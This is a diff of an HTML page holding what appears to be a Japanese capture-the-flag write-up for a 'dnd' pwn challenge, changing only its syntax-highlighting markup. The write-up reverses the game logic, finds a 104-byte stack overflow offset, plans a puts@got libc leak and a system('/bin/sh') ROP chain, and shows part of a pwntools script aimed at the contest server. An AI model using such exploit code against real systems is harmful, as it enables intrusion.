 <li>Pointsが-9</li>
 <li>Healthも-9</li>
 </ul>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>&gt;&gt;&gt; Round 1</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>&gt;&gt;&gt; Round 1</span></span>
 <span class="giallo-l"><span>Points: 0 | Health: 10 | Attack: 5</span></span>
 <span class="giallo-l"><span>New enemy! You are now facing off against: Tyrannus the Dragon (9 health, 9 damage)</span></span>
 <span class="giallo-l"><span>Do you want to [a]ttack or [r]un? </span></span>
@@ -184,7 +208,7 @@ no pie で no canary なのでろぷ?って感じ<br />
 <li>Pointsが+2</li>
 <li>Attack++</li>
 </ul>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>&gt;&gt;&gt; Round 1</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>&gt;&gt;&gt; Round 1</span></span>
 <span class="giallo-l"><span>Points: 0 | Health: 10 | Attack: 5</span></span>
 <span class="giallo-l"><span>New enemy! You are now facing off against: Glitchkin the Gremlin (2 health, 1 damage)</span></span>
 <span class="giallo-l"><span>Do you want to [a]ttack or [r]un? a</span></span>
@@ -198,44 +222,44 @@ no pie で no canary なのでろぷ?って感じ<br />
 <p>増減がどうなるか分かったのでもう一度while終了処理を見てみる<br />
 どうやら roundが0-4のうちにポイントが100未満かつ体力が1以上である必要があるらしい<br />
 とりあえず無限whileから抜け出すにはround5までに生き残れば良いらしい</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="cpp"><span class="giallo-l"><span style="color: #BB9AF7;">while</span><span style="color: #9ABDF5;">(</span><span style="color: #FF9E64;"> true</span><span style="color: #9ABDF5;"> ) {</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">if</span><span style="color: #9ABDF5;"> ((round </span><span style="color: #BB9AF7;">&lt;</span><span style="color: #FF9E64;"> 5</span><span style="color: #9ABDF5;">)</span><span style="color: #BB9AF7;"> &amp;&amp;</span><span style="color: #9ABDF5;"> (cVar1 </span><span style="color: #89DDFF;">=</span><span style="color: #C0CAF5;"> Game</span><span style="color: #89DDFF;">::</span><span style="color: #7AA2F7;">IsOver</span><span style="color: #9ABDF5;">(player_status)</span><span style="color: #89DDFF;">,</span><span style="color: #9ABDF5;"> cVar1 </span><span style="color: #BB9AF7;">!=</span><span style="color: #89DDFF;"> &#39;\x01&#39;</span><span style="color: #9ABDF5;">)) {</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  game_continue </span><span style="color: #89DDFF;">=</span><span style="color: #FF9E64;"> true</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">}</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">else</span><span style="color: #9ABDF5;"> {</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  game_continue </span><span style="color: #89DDFF;">=</span><span style="color: #FF9E64;"> false</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">}</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">if</span><span style="color: #9ABDF5;"> (</span><span style="color: #BB9AF7;">!</span><span style="color: #9ABDF5;">game_continue)</span><span style="color: #BB9AF7;"> break</span><span style="color: #89DDFF;">;</span></span></code></pre><pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="cpp"><span class="giallo-l"><span style="color: #C0CAF5;">undefined8 Game</span><span style="color: #89DDFF;">::</span><span style="color: #7AA2F7;">IsOver</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">char</span><span style="color: #9D7CD8;font-style: italic;"> *</span><span style="color: #E0AF68;">param_1</span><span style="color: #9ABDF5;">)</span></span>
+<pre class="giallo z-code" ><code data-lang="cpp"><span class="giallo-l"><span class="z-24">while</span><span class="z-18">(</span><span class="z-33"> true</span><span class="z-18"> ) {</span></span>
+<span class="giallo-l"><span class="z-24">if</span><span class="z-18"> ((</span><span class="z-30">round</span><span class="z-24"> &lt;</span><span class="z-33"> 5</span><span class="z-18">)</span><span class="z-24"> &amp;&amp;</span><span class="z-18"> (</span><span class="z-30">cVar1</span><span class="z-15"> =</span><span class="z-25"> Game</span><span class="z-15">::</span><span class="z-13">IsOver</span><span class="z-18">(</span><span class="z-30">player_status</span><span class="z-18">)</span><span class="z-15">,</span><span class="z-30"> cVar1</span><span class="z-24"> !=</span><span class="z-15"> &#39;\x01&#39;</span><span class="z-18">)) {</span></span>
+<span class="giallo-l"><span class="z-30">  game_continue</span><span class="z-15"> =</span><span class="z-33"> true</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">}</span></span>
+<span class="giallo-l"><span class="z-24">else</span><span class="z-18"> {</span></span>
+<span class="giallo-l"><span class="z-30">  game_continue</span><span class="z-15"> =</span><span class="z-33"> false</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">}</span></span>
+<span class="giallo-l"><span class="z-24">if</span><span class="z-18"> (</span><span class="z-24">!</span><span class="z-30">game_continue</span><span class="z-18">)</span><span class="z-24"> break</span><span class="z-15">;</span></span></code></pre><pre class="giallo z-code" ><code data-lang="cpp"><span class="giallo-l"><span class="z-25">undefined8 Game</span><span class="z-15">::</span><span class="z-13">IsOver</span><span class="z-18">(</span><span class="z-24">char</span><span class="z-19 z-i"> *</span><span class="z-29">param_1</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">{</span></span>
-<span class="giallo-l"><span>  undefined8 uVar1</span><span style="color: #89DDFF;">;</span></span>
+<span class="giallo-l"><span class="z-18">{</span></span>
+<span class="giallo-l"><span class="z-25">  undefined8 uVar1</span><span class="z-15">;</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">  // while終了のためにはこちらが必要</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  if</span><span style="color: #9ABDF5;"> ((</span><span style="color: #89DDFF;">*</span><span>param_1 </span><span style="color: #BB9AF7;">&lt;</span><span style="color: #FF9E64;"> 100</span><span style="color: #9ABDF5;">)</span><span style="color: #BB9AF7;"> &amp;&amp;</span><span style="color: #9ABDF5;"> (</span><span style="color: #FF9E64;">0</span><span style="color: #BB9AF7;"> &lt;</span><span style="color: #C0CAF5;"> param_1</span><span style="color: #9ABDF5;">[</span><span style="color: #FF9E64;">1</span><span style="color: #9ABDF5;">])) {</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">    uVar1 </span><span style="color: #89DDFF;">=</span><span style="color: #FF9E64;"> 0</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  }</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  else</span><span style="color: #9ABDF5;"> {</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">    uVar1 </span><span style="color: #89DDFF;">=</span><span style="color: #FF9E64;"> 1</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  }</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;font-style: italic;">  return</span><span> uVar1</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">}</span></span></code></pre>
+<span class="giallo-l"><span class="z-5 z-i">  // while終了のためにはこちらが必要</span></span>
+<span class="giallo-l"><span class="z-24">  if</span><span class="z-18"> ((</span><span class="z-15">*</span><span class="z-25">param_1</span><span class="z-24"> &lt;</span><span class="z-33"> 100</span><span class="z-18">)</span><span class="z-24"> &amp;&amp;</span><span class="z-18"> (</span><span class="z-33">0</span><span class="z-24"> &lt;</span><span class="z-25"> param_1</span><span class="z-18">[</span><span class="z-33">1</span><span class="z-18">])) {</span></span>
+<span class="giallo-l"><span class="z-30">    uVar1</span><span class="z-15"> =</span><span class="z-33"> 0</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  }</span></span>
+<span class="giallo-l"><span class="z-24">  else</span><span class="z-18"> {</span></span>
+<span class="giallo-l"><span class="z-30">    uVar1</span><span class="z-15"> =</span><span class="z-33"> 1</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  }</span></span>
+<span class="giallo-l"><span class="z-24 z-i">  return</span><span class="z-25"> uVar1</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">}</span></span></code></pre>
 <p>そしたら<code>DidWin()</code>関数による勝敗の処理を見てみる。pointsが100以上なら勝ちらしいが意味が分からない。<br />
 <code>*param_1</code>が符号なしで比較されるとしたらPointsが負数になると良いかもしれない -&gt; 負けてPointsをマイナスになるようにしてみると Healthが0以下になるかroundが5回終了するたびに<code>win</code>が実行された。<br />
 何故Pointsが負数になると比較処理で100以上と判定されるのかは未だに謎(おそらくunsignedなcharに負数を与えてifで比較するとcharがintに拡張されて正数になるから?)</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="cpp"><span class="giallo-l"><span>cVar1 </span><span style="color: #89DDFF;">=</span><span style="color: #C0CAF5;"> Game</span><span style="color: #89DDFF;">::</span><span style="color: #7AA2F7;">DidWin</span><span style="color: #9ABDF5;">(</span><span>player_status</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">if</span><span style="color: #9ABDF5;"> (</span><span>cVar1 </span><span style="color: #BB9AF7;">==</span><span style="color: #89DDFF;"> &#39;\0&#39;</span><span style="color: #9ABDF5;">) {</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">lose</span><span style="color: #9ABDF5;">()</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">}</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">else</span><span style="color: #9ABDF5;"> {</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">win</span><span style="color: #9ABDF5;">()</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">}</span></span></code></pre><pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="cpp"><span class="giallo-l"><span style="color: #BB9AF7;">bool</span><span style="color: #C0CAF5;"> Game</span><span style="color: #89DDFF;">::</span><span style="color: #7AA2F7;">DidWin</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">byte</span><span style="color: #9D7CD8;font-style: italic;"> *</span><span style="color: #E0AF68;">param_1</span><span style="color: #9ABDF5;">)</span></span>
+<pre class="giallo z-code" ><code data-lang="cpp"><span class="giallo-l"><span class="z-25">cVar1</span><span class="z-15"> =</span><span class="z-25"> Game</span><span class="z-15">::</span><span class="z-13">DidWin</span><span class="z-18">(</span><span class="z-25">player_status</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">if</span><span class="z-18"> (</span><span class="z-25">cVar1</span><span class="z-24"> ==</span><span class="z-15"> &#39;\0&#39;</span><span class="z-18">) {</span></span>
+<span class="giallo-l"><span class="z-13">lose</span><span class="z-18">()</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">}</span></span>
+<span class="giallo-l"><span class="z-24">else</span><span class="z-18"> {</span></span>
+<span class="giallo-l"><span class="z-13">win</span><span class="z-18">()</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">}</span></span></code></pre><pre class="giallo z-code" ><code data-lang="cpp"><span class="giallo-l"><span class="z-24">bool</span><span class="z-25"> Game</span><span class="z-15">::</span><span class="z-13">DidWin</span><span class="z-18">(</span><span class="z-25">byte</span><span class="z-19 z-i"> *</span><span class="z-29">param_1</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">{</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;font-style: italic;">  return</span><span style="color: #FF9E64;"> 99</span><span style="color: #BB9AF7;"> &lt;</span><span style="color: #89DDFF;"> *</span><span>param_1</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">}</span></span></code></pre>
+<span class="giallo-l"><span class="z-18">{</span></span>
+<span class="giallo-l"><span class="z-24 z-i">  return</span><span class="z-33"> 99</span><span class="z-24"> &lt;</span><span class="z-15"> *</span><span class="z-25">param_1</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">}</span></span></code></pre>
 <p>なんやかんやで<code>win</code>の<code>fgets</code>まで行くスクリプトが書けたので、後はoffset等を求めていく。win関数のfgets終了直後の状態は以下の通り。<br />
 <code>0x41414141...</code>が入力したAの羅列である。<code>0x0000000000402c79</code>がmainへのretaddrなので、offsetは<code>8*13 = 104bytes</code>となる。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>0x7fffffffe0c0: 0x4141414141414141      0x00007fffffff000a</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>0x7fffffffe0c0: 0x4141414141414141      0x00007fffffff000a</span></span>
 <span class="giallo-l"><span>0x7fffffffe0d0: 0x00007fffffffe100      0x00007fffffffe150</span></span>
 <span class="giallo-l"><span>0x7fffffffe0e0: 0x00007fffffffe120      0x0000000000403820</span></span>
 <span class="giallo-l"><span>0x7fffffffe0f0: 0x0000000000000001      0x00007fffffffe150</span></span>
@@ -245,147 +269,168 @@ no pie で no canary なのでろぷ?って感じ<br />
 <p>libcリークしたいのでputsを使ってputsのアドレスをリークしたい。<br />
 <code>dnd_pathced</code>の中には<code>pop rdi; ret</code>が無いため関数呼び出しができないことに気づく。libcを使いたいが、そのベースアドレスを求めるためにROPしているのであって本末転倒である。</p>
 <p>下記よりret2csuは使えない(glibc2.34以上が使えない)</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>[figaro@figaro-endeavour dnd]$ strings libc.so.6 | grep version</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>[figaro@figaro-endeavour dnd]$ strings libc.so.6 | grep version</span></span>
 <span class="giallo-l"><span>...</span></span>
 <span class="giallo-l"><span>GNU C Library (Ubuntu GLIBC 2.39-0ubuntu8.4) stable release version 2.39.</span></span>
 <span class="giallo-l"><span>...</span></span></code></pre>
 <p>pwntoolsは認識しないが、ROPgadgetしたら<code>pop rdi; nop; pop rbp; ret</code>を見つけたのでこれを使ってみる。<br />
 win関数の一回目で<code>puts(puts@got)</code>を行ってlibc baseをリークし、そのまま二回目のwin関数を実行させる。二回目のwin関数で<code>system("/bin/sh")</code>を行って終了。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="python"><span class="giallo-l"><span style="color: #7DCFFF;">from</span><span> pwn</span><span style="color: #7DCFFF;"> import</span><span style="color: #89DDFF;"> *</span></span>
+<pre class="giallo z-code" ><code data-lang="python"><span class="giallo-l"><span class="z-14">from</span><span> pwn</span><span class="z-14"> import</span><span class="z-15"> *</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">bin</span><span style="color: #89DDFF;"> = &#39;</span><span style="color: #9ECE6A;">./dnd_patched</span><span style="color: #89DDFF;">&#39;</span></span>
-<span class="giallo-l"><span>elf</span><span style="color: #89DDFF;"> =</span><span> context</span><span style="color: #89DDFF;">.</span><span>binary</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> ELF</span><span style="color: #9ABDF5;">(</span><span style="color: #0DB9D7;">bin</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>libc</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> ELF</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">./libc.so.6</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
+<span class="giallo-l"><span class="z-1">bin</span><span class="z-15"> = &#39;</span><span class="z-20">./dnd_patched</span><span class="z-15">&#39;</span></span>
+<span class="giallo-l"><span>elf</span><span class="z-15"> =</span><span> context</span><span class="z-15">.</span><span>binary</span><span class="z-15"> =</span><span class="z-13"> ELF</span><span class="z-18">(</span><span class="z-1">bin</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>libc</span><span class="z-15"> =</span><span class="z-13"> ELF</span><span class="z-18">(</span><span class="z-15">&#39;</span><span class="z-20">./libc.so.6</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">#p = process(bin)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> remote</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">dnd.chals.damctf.xyz</span><span style="color: #89DDFF;">&#39;,</span><span style="color: #FF9E64;"> 30813</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>cnt</span><span style="color: #89DDFF;"> =</span><span style="color: #FF9E64;"> 1</span></span>
+<span class="giallo-l"><span class="z-5 z-i">#p = process(bin)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15"> =</span><span class="z-13"> remote</span><span class="z-18">(</span><span class="z-15">&#39;</span><span class="z-20">dnd.chals.damctf.xyz</span><span class="z-15">&#39;,</span><span class="z-33"> 30813</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>cnt</span><span class="z-15"> =</span><span class="z-33"> 1</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">while</span><span> cnt</span><span style="color: #BB9AF7;"> &lt;=</span><span style="color: #FF9E64;"> 5</span><span style="color: #89DDFF;">:</span></span>
-<span class="giallo-l"><span>    p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">Health: </span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>    current_health</span><span style="color: #89DDFF;"> =</span><span style="color: #0DB9D7;"> int</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39; &#39;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">,</span><span style="color: #FF9E64;"> 10</span><span style="color: #9ABDF5;">)</span></span>
+<span class="giallo-l"><span class="z-24">while</span><span> cnt</span><span class="z-24"> &lt;=</span><span class="z-33"> 5</span><span class="z-15">:</span></span>
+<span class="giallo-l"><span>    p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">Health: </span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>    current_health</span><span class="z-15"> =</span><span class="z-1"> int</span><span class="z-18">(</span><span class="z-25">p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-15">&#39; &#39;</span><span class="z-18">)</span><span class="z-15">,</span><span class="z-33"> 10</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>    p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">Attack: </span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>    current_attack</span><span style="color: #89DDFF;"> =</span><span style="color: #0DB9D7;"> int</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39;\n&#39;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">,</span><span style="color: #FF9E64;"> 10</span><span style="color: #9ABDF5;">)</span></span>
+<span class="giallo-l"><span>    p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">Attack: </span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>    current_attack</span><span class="z-15"> =</span><span class="z-1"> int</span><span class="z-18">(</span><span class="z-25">p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-15">&#39;\n&#39;</span><span class="z-18">)</span><span class="z-15">,</span><span class="z-33"> 10</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>    p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">(</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>    monster_health</span><span style="color: #89DDFF;"> =</span><span style="color: #0DB9D7;"> int</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39; &#39;,</span><span style="color: #FF9E64;"> 10</span><span style="color: #9ABDF5;">))</span></span>
+<span class="giallo-l"><span>    p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">(</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>    monster_health</span><span class="z-15"> =</span><span class="z-1"> int</span><span class="z-18">(</span><span class="z-25">p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-15">&#39; &#39;,</span><span class="z-33"> 10</span><span class="z-18">))</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>    p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">, </span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>    monster_damage</span><span style="color: #89DDFF;"> =</span><span style="color: #0DB9D7;"> int</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39; &#39;,</span><span style="color: #FF9E64;"> 10</span><span style="color: #9ABDF5;">))</span></span>
+<span class="giallo-l"><span>    p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">, </span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>    monster_damage</span><span class="z-15"> =</span><span class="z-1"> int</span><span class="z-18">(</span><span class="z-25">p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-15">&#39; &#39;,</span><span class="z-33"> 10</span><span class="z-18">))</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">    print</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">f</span><span style="color: #9ECE6A;">&#39;current_health: </span><span style="color: #BB9AF7;">{</span><span style="color: #C0CAF5;">current_health</span><span style="color: #BB9AF7;">}</span><span style="color: #9ECE6A;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">    print</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">f</span><span style="color: #9ECE6A;">&#39;current_attack: </span><span style="color: #BB9AF7;">{</span><span style="color: #C0CAF5;">current_attack</span><span style="color: #BB9AF7;">}</span><span style="color: #9ECE6A;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">    print</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">f</span><span style="color: #9ECE6A;">&#39;monster_health: </span><span style="color: #BB9AF7;">{</span><span style="color: #C0CAF5;">monster_health</span><span style="color: #BB9AF7;">}</span><span style="color: #9ECE6A;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">    print</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">f</span><span style="color: #9ECE6A;">&#39;monster_damage: </span><span style="color: #BB9AF7;">{</span><span style="color: #C0CAF5;">monster_damage</span><span style="color: #BB9AF7;">}</span><span style="color: #9ECE6A;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"></span>
-<span class="giallo-l"></span>
-<span class="giallo-l"><span>    p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">[r]un? </span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    if</span><span style="color: #89DDFF;"> (</span><span>current_attack</span><span style="color: #BB9AF7;"> &lt;=</span><span> monster_health</span><span style="color: #89DDFF;">):</span></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">        print</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">send attack</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>        p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">a</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    else</span><span style="color: #89DDFF;">:</span></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">        print</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">send run</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>        p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">r</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"></span>
-<span class="giallo-l"><span>    p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvline</span><span style="color: #9ABDF5;">()</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    if</span><span style="color: #89DDFF;"> &#39;</span><span style="color: #9ECE6A;">Congratulations</span><span style="color: #89DDFF;">&#39;</span><span style="color: #BB9AF7;"> in f</span><span style="color: #9ECE6A;">&#39;</span><span style="color: #BB9AF7;">{</span><span style="color: #C0CAF5;">p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvline</span><span style="color: #9ABDF5;">()</span><span style="color: #BB9AF7;">}</span><span style="color: #9ECE6A;">&#39;</span><span style="color: #89DDFF;">:</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">        break</span></span>
-<span class="giallo-l"></span>
-<span class="giallo-l"><span>    cnt</span><span style="color: #89DDFF;">+=</span><span style="color: #FF9E64;">1</span></span>
+<span class="giallo-l"><span class="z-1">    print</span><span class="z-18">(</span><span class="z-24">f</span><span class="z-20">&#39;current_health: </span><span class="z-24">{</span><span class="z-25">current_health</span><span class="z-24">}</span><span class="z-20">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-1">    print</span><span class="z-18">(</span><span class="z-24">f</span><span class="z-20">&#39;current_attack: </span><span class="z-24">{</span><span class="z-25">current_attack</span><span class="z-24">}</span><span class="z-20">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-1">    print</span><span class="z-18">(</span><span class="z-24">f</span><span class="z-20">&#39;monster_health: </span><span class="z-24">{</span><span class="z-25">monster_health</span><span class="z-24">}</span><span class="z-20">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-1">    print</span><span class="z-18">(</span><span class="z-24">f</span><span class="z-20">&#39;monster_damage: </span><span class="z-24">{</span><span class="z-25">monster_damage</span><span class="z-24">}</span><span class="z-20">&#39;</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #FF9E64;">POP_RDI_NOP_POP_RBP_RET</span><span style="color: #89DDFF;"> =</span><span style="color: #BB9AF7;"> 0x</span><span style="color: #FF9E64;">0000000000402640</span></span>
-<span class="giallo-l"><span style="color: #FF9E64;">RET</span><span style="color: #89DDFF;"> =</span><span style="color: #BB9AF7;"> 0x</span><span style="color: #FF9E64;">000000000040201a</span></span>
